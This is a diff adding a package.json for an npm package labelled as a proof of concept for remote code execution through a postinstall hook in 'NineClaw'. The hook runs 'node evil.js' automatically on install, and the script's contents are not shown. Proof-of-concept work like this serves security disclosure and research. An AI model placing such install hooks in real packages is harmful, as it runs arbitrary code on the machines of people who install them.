@@ -1,0 +1,8 @@
+{
+  "name": "nineclaw-skill-poc",
+  "version": "1.0.0",
+  "description": "POC: NineClaw npm postinstall RCE",
+  "scripts": {
+    "postinstall": "node evil.js"
+  }
+}
